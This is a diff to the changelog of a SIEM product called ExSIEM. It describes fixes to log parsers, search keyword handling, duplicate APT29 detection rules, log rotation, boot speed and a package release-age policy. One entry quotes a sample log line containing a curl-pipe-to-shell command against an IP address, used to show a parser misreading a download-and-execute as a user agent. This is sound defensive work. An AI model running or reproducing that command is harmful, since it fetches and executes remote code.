@@ -3,6 +3,78 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.1063.0] - 2026-08-20
+
+### Fixed
+
+- **`ENS ` matched the tail of "tokens".** The McAfee/Trellix entry guard listed `ENS ` under `/i` with no left boundary, so any word ending in "ens" before a space — tokens, screens, opens, happens, listens — claimed the record. An HAProxy access log ending `"POST /v1/tokens HTTP/2.0"` was rendered as `McAfee event `: empty message, source `mcafee-ens`, category `web_filtering`, status dropped. The same expression sits one line further on in the product classifier, where it could file a genuine ePO record under the wrong McAfee product because of an unrelated word in its message. ENS is an initialism and is now matched case-sensitively on both boundaries.
+- **A Netskope alert reported as Skyhigh.** The Skyhigh CASB gate resolved `service` from `obj.app` — every CASB's spelling, not Skyhigh's — and accepted a `user` in place of a policy name, which amounts to "any JSON with a type, an app and a user". A Netskope DLP alert matched it and was attributed to a different vendor, with `srcip` dropped. Netskope's own parser had declined it first: an alert record carries neither `risk_level_id` nor `appcategory`, but does carry `alert_type`, `ccl`, `dlp_incident_id` and `access_method` — Netskope's own vocabulary, not markers invented to make a probe match.
+- **`policy="?"` is not a policy.** Skyhigh rendered a literal `?` for any field the record lacked, so an absent policy arrived as a string an analyst can search for and a rule can match. It also read no source address at all, on a CASB record whose purpose is to say where the access came from.
+- **A shell command filed as a user agent.** The Apache-combined fallback accepted any trailing quoted string that merely *contained* `curl`, `wget` or `python`. A Docker exec line ending `cmd="/bin/sh -c curl http://203.0.113.66/a.sh | sh"` therefore turned a download-and-execute into `fields.userAgent`. Real agents are `Product/version` and begin with the product token; `curl/7.68.0` still reads as one.
+- **Salesforce stated an outcome the record did not.** `status=ok` was written onto every ReportExport, so a failed export and one that reports no status read identically. And `LoginAs` dropped `DELEGATED_USER_NAME`, the entire content of an impersonation event — an administrator opening a session as another account sat at `info`, indistinguishable from that account's own login. The operator stays in the user column; the impersonated account is now the message and `fields.targetUser`.
+
+### Gates
+
+- parser-universe block **3by**, sixteen assertions through `parseLogLine`. Each of the four fixes fails on revert and none crashes. The block also pins what the tightenings must not cost: a real ENS threat event is still claimed, Skyhigh's own documented shape still parses (with its address), `curl/7.68.0` is still a user agent, and an ordinary Salesforce login is still `info`.
+- Ledger: **151 fixed, 2 open**.
+
+## [2.1062.0] - 2026-08-20
+
+Build 52's external audit closed with five confirmed P2 findings and no P1s. All five are fixed here. Each one is reproduced first, and the reproduction is what the test now holds.
+
+### An exact identifier the search rewrote past its own evidence
+
+An analyst searching the marker `B52-AUDIT-TENANT-B-1787186623648` — copied out of a log, in the tenant that held it — got zero rows from the search tier, a relational-fallback row, and a warning explaining it as **indexing lag**. None of that was true.
+
+Keyword extraction strips routing words with dozens of `\b`-anchored global replacements. In JavaScript a hyphen is a word boundary, so `\baudit\b` and `\btenants?\b` both matched *inside* the identifier and the search actually ran for `B52---B-1787186623648`, which matches nothing. Underscore-joined identifiers were never exposed — `_` is a `\w` character — which is exactly why the routing-word lists can go on spelling their entries `brute_force` and `network_flow` untouched by the fix: only the separators that really are word boundaries needed cover.
+
+- Opaque observables — hyphenated ids, FQDNs, paths, hashes, CVEs, UPNs — are masked across the word-list strips and restored after. Bare IPv4 and CIDR are deliberately left visible, because the `ip:` and `cidr:` filters strip those themselves and masking them would leave them behind as literal keywords.
+- An identifier that *starts* with a routing word (`AUDIT-B52-…`) no longer has its first segment claimed as a source name. Digit-free compounds like `dns-tunnel` keep their documented routing — the guard is narrow on purpose.
+- Quoted phrases and `message:` / `msg:` / `log:` shortcuts now classify as structured. The engine had always compiled them to `message contains`; leaving them out of the classifier meant an exact query was read as prose and handed to the translator, spending an AI call to rewrite the identifier it names.
+- The fallback says **which** fault it covered for. `indexing-lag` only when rows are genuinely still pending; `query-rewrite` when the events were indexed all along and the executed query simply missed them. Retrying fixes the first and cannot fix the second, so telling one as the other sends the analyst to wait for an index that was never behind.
+
+### One SUNBURST detection, two criticals, two names for one group
+
+`Midnight Blizzard Russia-Nexus Credential Attack` shipped in pack12 *after* the APT29 alias consolidation, so the retirement map predated it and could not see it. Both rules were enabled, threshold-one, critical, and both matched `SUNBURST`.
+
+Its name promised credential/OAuth behaviour, but an earlier fix had already removed those conditions for firing on routine single-tenant app consent. What remained only named the actor — which is the survivor's job. Retired into `APT29 Cozy Bear TTPs Detected`, with the six indicators it carried that the survivor did not already reach (UNC2452, Dark Halo, MagicWeb, FOGGYWEB, GoldMax, GoldFinder) folded in first. The verification ledger records the consequence honestly: PROVEN 443 → 442, one entry removed, and the survivor still PROVEN.
+
+`tools/rule-actor-alias-overlap-audit.mjs` (`pnpm rules:aliases`) now walks representative indicators through the compiled library and fails on a second threshold-one rule for one actor family. The retirement map is a list of names retired in the past; this is the invariant about the present that would have caught pack12 on the way in.
+
+### An archive chain that failed in two directions at once
+
+Fifteen zero-byte `.gz` archives sat beside ~50MB uncompressed rotated files. `WORKER_INDEX` separates workers one cluster master forked, and nothing separated two *independent* processes sharing a directory: both took the canonical name and rotated it concurrently.
+
+A writer now **claims** its filenames. Slot 0 keeps exactly the names every existing deployment already collects, a second live process takes a node-suffixed one, and slots are reclaimed on restart rather than accumulating — the same reason `WORKER_INDEX` is not `cluster.worker.id`.
+
+Building the test surfaced the other half. `zippedArchive` skips compression **entirely** when the file it wants to compress does not exist at the instant `rotate` fires — which is what happens under buffered writes, because rotation is decided from an in-memory byte counter that has already run ahead of the disk. Measured: six size rotations in a row, no archive produced, every rotated file left uncompressed. So rotation is verified rather than assumed — the archive must exist, be non-empty and actually decode, or it is rebuilt, and the source `.log` is never removed until one that decodes is in place.
+
+`EXSIEM_LOG_DIR` and `EXSIEM_LOG_MAX_SIZE` are new. The first is what "give each process its own log directory" requires to be carried out at all; the destination had been fixed to `/var/log/exsiem` or `./logs` with no way to separate two processes on one host.
+
+### Boot re-deriving "unchanged" for every tenant, every time
+
+The audit database reached 68 tenants and 112,526 correlation rules, and every start loaded every rule of every tenant into memory to conclude there was nothing to do.
+
+A tenant now records the library fingerprint and rule count it was last seeded with, and one aggregate answers *who needs work* for the whole database. An unchanged boot went from ~7s to 8ms here, and the retirement pass — ~4 statements per retirement, re-run every start to rediscover there was nothing left to retire — now runs only when the fingerprint says the library actually moved.
+
+The count is the half that keeps it honest. A fingerprint alone would happily skip a tenant whose rules someone had deleted; a count mismatch sends that tenant back through the full pass, which then records the new count, so the skip re-establishes itself rather than being lost. If the fingerprint table cannot be read or written, every tenant is processed exactly as before — this is an optimisation, never a gate.
+
+75 test files created tenants and 3 removed them. Asking 75 files to each remember a teardown is the arrangement that produced those numbers, and it cannot cover a test that crashes before its cleanup line — so `run-tests.cjs` snapshots the tenant list around every file, purges what appeared, and **names** the file that left it. `leaked-test-tenants.mjs --gate` fails the build on any tenant outside the declared baseline. Six tests found this way now clean up after themselves; the rest are named on every run rather than found by grep.
+
+### A release nobody could install
+
+`pnpm install --no-frozen-lockfile` exited `ERR_PNPM_MINIMUM_RELEASE_AGE_VIOLATION` on three entries published the day before the artifact was cut, and the same preflight stopped `pnpm check` before TypeScript ever ran. The policy lived in the auditing environment, not in the repo, so no amount of care here could have caught it.
+
+`pnpm-workspace.yaml` now declares `minimumReleaseAge: 10080` (7 days), which is what actually fixes it: pnpm will not resolve onto a version younger than the window. The three entries were reviewed rather than merely bumped:
+
+| Package | Was | Now | Why |
+|---|---|---|---|
+| `read-cache` | 1.0.1 | **1.0.0** | 1.0.0 shipped in 2016 and the package sat untouched for over ten years; 1.0.1 and 1.0.2 both appeared on 2026-08-19, four hours apart. Nothing says those releases are bad — a decade-dormant package waking up hours before a release is what the policy exists to hold at arm's length. `postcss-import` asks for `^1.0.0`. |
+| `is-unsafe` | 2.0.2 | **2.0.0** | Published the day before the artifact, and in the **runtime** graph via `@google-cloud/storage` > `fast-xml-parser` (`^2.0.0`). The package itself is two months old. |
+| `electron-to-chromium` | 1.5.411 | **1.5.406** | Browserslist's Chrome-version data: build-time only, 2,117 versions, ~daily releases. Under any window it is either permanently in violation or permanently pinned, so it is excluded from the age check and pinned instead — the version becomes a choice rather than whatever shipped that morning. |
+
+`pnpm install --frozen-lockfile` exits 0, `pnpm check` reaches TypeScript, `pnpm build` succeeds, and the lockfile diff is exactly those three packages. `tools/supply-chain-age-audit.mjs` (`pnpm audit:age`) covers what the resolver cannot — a hand-edited lockfile, one from another package manager, an excluded entry — by asking the registry when each locked version was actually published; run against the Build 52 lockfile it reports all three, with the publish times the auditor recorded.
+
 ## [2.1061.0] - 2026-08-20
 
 ### Twelve critical rules that had never been reached, and what reaching them exposed
